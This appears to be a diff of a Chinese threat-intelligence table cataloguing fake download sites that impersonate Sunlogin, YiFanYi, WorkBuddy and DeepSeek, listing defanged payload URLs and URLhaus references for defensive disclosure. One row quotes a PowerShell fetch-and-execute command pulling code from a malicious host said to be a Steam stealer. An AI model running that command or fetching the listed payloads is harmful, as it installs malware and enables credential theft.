@@ -114,29 +114,29 @@
 >
 > &emsp;为确保安全，网站地址将用 “hxxps://” 与 “[.]” 进行替换。**切勿尝试访问表格中列出的任何网址**。
 
-|    日期    |                    URL                    |             类别             |                           有效载荷                           |                         URLhaus                          | 编号 |
-| :--------: | :---------------------------------------: | :--------------------------: | :----------------------------------------------------------: | :------------------------------------------------------: | :--: |
-| 2026/12/28 |      (回头看) hxxps://sunlogim[.]com      |   **仿冒向日葵、传播病毒**   |  hxxps://pcdanbbc[.]appdlhub[.]workers[.]dev/sunlogim[.]zip  | [URLhaus Database](https://urlhaus.abuse.ch/url/4364774) | 1355 |
-| 2026/12/28 |    (回头看) hxxps://app-yifanyi[.]com     |   **仿冒易翻译、传播病毒**   | hxxps://app-yifanyi[.]com/generated_pages/moban30/static/download/Setup[.]zip |                            无                            | 1356 |
-| 2026/12/28 |         hxxps://ai-yifanyi[.]com          |   **仿冒易翻译、传播病毒**   | hxxps://ai-yifanyi[.]com/generated_pages/moban39/static/download/Setup[.]zip |                            无                            | 1357 |
-| 2026/12/28 |       hxxps://yifanyi-ai[.]com[.]cn       |   **仿冒易翻译、传播病毒**   | hxxps://guanwangxz[.]oss-ap-southeast-3[.]aliyuncs[.]com/%E6%AD%A3%E5%BC%8F%E7%89%88-setup-6[.]1[.]2[.]zip | [URLhaus Database](https://urlhaus.abuse.ch/url/4372428) | 1358 |
-| 2026/12/28 |           hxxps://yfanyi[.]com            |   **仿冒易翻译、传播病毒**   | hxxps://www[.]yfanyi[.]com/downloads/%E6%98%93%E7%BF%BB%E8%AF%91Setup_5[.]2[.]8[.]0[.]zip |                            无                            | 1359 |
-| 2026/12/28 |          hxxps://yifanylgw[.]com          |   **仿冒易翻译、传播病毒**   | hxxps://xiazaiyunjiasu-oss-albcn-aliliyuncs-alyxzfwq[.]top/YiFanYi_Setup[.]zip | [URLhaus Database](https://urlhaus.abuse.ch/url/4372501) | 1360 |
-| 2026/12/28 |       hxxps://workbuddyb[.]com[.]cn       | **仿冒 WorkBuddy、传播病毒** |   (随机跳转) hxxps://303web[.]cdn-workbuddy[.]com[.]cn 等    |                            无                            | 1361 |
-| 2026/12/28 | hxxps://303web[.]cdn-workbuddy[.]com[.]cn | **仿冒 WorkBuddy、传播病毒** | hxxps://assssqqqs222222233[.]tos-cn-beijing[.]volces[.]com/tianxiasetup[.]zip |                            无                            | 1362 |
-| 2026/12/28 | hxxps://1509web[.]cdn-workbuddy[.]com.cn  | **仿冒 WorkBuddy、传播病毒** |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1363 |
-| 2026/12/28 | hxxps://888web[.]cdn-workbuddy[.]com[.]cn | **仿冒 WorkBuddy、传播病毒** |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1364 |
-| 2026/12/28 | hxxps://730web[.]cdn-workbuddy[.]com[.]cn | **仿冒 WorkBuddy、传播病毒** |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1365 |
-| 2026/12/29 |    hxxps://www[.]xdyx[.]eu[.]cc/dpluck    |       **传播银狐木马**       |                       有，载荷提取失败                       |                            无                            | 1366 |
-| 2026/12/29 |         hxxps://deepseek-bg[.]com         | **仿冒 DeepSeek、传播病毒**  |             hxxps://www[.]xdyx[.]eu[.]cc/dpluck              |                            无                            | 1367 |
-| 2026/12/29 |         hxxps://deepseek-gd[.]com         | **仿冒 DeepSeek、传播病毒**  |                           同 1367                            |                            无                            | 1368 |
-| 2026/12/29 |         hxxps://deepseek-vx[.]com         | **仿冒 DeepSeek、传播病毒**  |                           同 1367                            |                            无                            | 1369 |
-| 2026/12/29 |         hxxps://deepseekch[.]com          | **仿冒 DeepSeek、传播病毒**  |                           同 1367                            |                            无                            | 1370 |
-| 2026/12/29 |         hxxps://deepseekch[.]net          | **仿冒 DeepSeek、传播病毒**  |                           同 1367                            |                            无                            | 1371 |
-| 2026/12/29 |          hxxps://deeepseek[.]org          | **仿冒 DeepSeek、传播病毒**  |                           同 1367                            |                            无                            | 1372 |
-| 2026/12/29 |      hxxps://deepseek-og[.]com[.]cn       | **仿冒 DeepSeek、传播病毒**  |         hxxps://yegkjasgjsg[.]club/DeepSeek%20[.]zip         |                            无                            | 1373 |
-| 2026/12/29 |         hxxps://bilibili-cn[.]com         |  **Steam 窃密 / 后门木马**   | iex ((Invoke-WebRequest 'hxxps://bilibili-cn[.]com/optimizer' -UseBasicParsing).Content) |                            无                            | 1374 |
-|   ——————   |           ————————————————————            |       ———————————————        |                ——————————————————————————————                |                        ——————————                        | ———  |
+|    日期    |                    URL                    |              类别              |                           有效载荷                           |                         URLhaus                          | 编号 |
+| :--------: | :---------------------------------------: | :----------------------------: | :----------------------------------------------------------: | :------------------------------------------------------: | :--: |
+| 2026/12/28 |      (回头看) hxxps://sunlogim[.]com      |    **仿冒向日葵、传播病毒**    |  hxxps://pcdanbbc[.]appdlhub[.]workers[.]dev/sunlogim[.]zip  | [URLhaus Database](https://urlhaus.abuse.ch/url/4364774) | 1355 |
+| 2026/12/28 |    (回头看) hxxps://app-yifanyi[.]com     |    **仿冒易翻译、传播病毒**    | hxxps://app-yifanyi[.]com/generated_pages/moban30/static/download/Setup[.]zip |                            无                            | 1356 |
+| 2026/12/28 |         hxxps://ai-yifanyi[.]com          |    **仿冒易翻译、传播病毒**    | hxxps://ai-yifanyi[.]com/generated_pages/moban39/static/download/Setup[.]zip |                            无                            | 1357 |
+| 2026/12/28 |       hxxps://yifanyi-ai[.]com[.]cn       |    **仿冒易翻译、传播病毒**    | hxxps://guanwangxz[.]oss-ap-southeast-3[.]aliyuncs[.]com/%E6%AD%A3%E5%BC%8F%E7%89%88-setup-6[.]1[.]2[.]zip | [URLhaus Database](https://urlhaus.abuse.ch/url/4372428) | 1358 |
+| 2026/12/28 |           hxxps://yfanyi[.]com            |    **仿冒易翻译、传播病毒**    | hxxps://www[.]yfanyi[.]com/downloads/%E6%98%93%E7%BF%BB%E8%AF%91Setup_5[.]2[.]8[.]0[.]zip |                            无                            | 1359 |
+| 2026/12/28 |          hxxps://yifanylgw[.]com          |    **仿冒易翻译、传播病毒**    | hxxps://xiazaiyunjiasu-oss-albcn-aliliyuncs-alyxzfwq[.]top/YiFanYi_Setup[.]zip | [URLhaus Database](https://urlhaus.abuse.ch/url/4372501) | 1360 |
+| 2026/12/28 |       hxxps://workbuddyb[.]com[.]cn       |  **仿冒 WorkBuddy、传播病毒**  |   (随机跳转) hxxps://303web[.]cdn-workbuddy[.]com[.]cn 等    |                            无                            | 1361 |
+| 2026/12/28 | hxxps://303web[.]cdn-workbuddy[.]com[.]cn |  **仿冒 WorkBuddy、传播病毒**  | hxxps://assssqqqs222222233[.]tos-cn-beijing[.]volces[.]com/tianxiasetup[.]zip |                            无                            | 1362 |
+| 2026/12/28 | hxxps://1509web[.]cdn-workbuddy[.]com.cn  |  **仿冒 WorkBuddy、传播病毒**  |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1363 |
+| 2026/12/28 | hxxps://888web[.]cdn-workbuddy[.]com[.]cn |  **仿冒 WorkBuddy、传播病毒**  |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1364 |
+| 2026/12/28 | hxxps://730web[.]cdn-workbuddy[.]com[.]cn |  **仿冒 WorkBuddy、传播病毒**  |  同 1362，仅在必应搜索结果中点击该链接时才会跳转至恶意网站   |                            无                            | 1365 |
+| 2026/12/29 |    hxxps://www[.]xdyx[.]eu[.]cc/dpluck    |        **传播银狐木马**        |                       有，载荷提取失败                       |                            无                            | 1366 |
+| 2026/12/29 |         hxxps://deepseek-bg[.]com         |  **仿冒 DeepSeek、传播病毒**   |             hxxps://www[.]xdyx[.]eu[.]cc/dpluck              | [URLhaus Database](https://urlhaus.abuse.ch/url/4389619) | 1367 |
+| 2026/12/29 |         hxxps://deepseek-gd[.]com         |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1368 |
+| 2026/12/29 |         hxxps://deepseek-vx[.]com         |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1369 |
+| 2026/12/29 |         hxxps://deepseekch[.]com          |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1370 |
+| 2026/12/29 |         hxxps://deepseekch[.]net          |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1371 |
+| 2026/12/29 |          hxxps://deeepseek[.]org          |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1372 |
+| 2026/12/29 |      hxxps://deepseek-og[.]com[.]cn       |  **仿冒 DeepSeek、传播病毒**   |         hxxps://yegkjasgjsg[.]club/DeepSeek%20[.]zip         |                            无                            | 1373 |
+| 2026/12/29 |         hxxps://bilibili-cn[.]com         | **传播 Steam 窃密 / 后门木马** | iex ((Invoke-WebRequest 'hxxps://bilibili-cn[.]com/optimizer' -UseBasicParsing).Content) |                            无                            | 1374 |
+|   ——————   |           ————————————————————            |        ———————————————         |                ——————————————————————————————                |                        ——————————                        | ———  |
 
 > [!NOTE]
 >
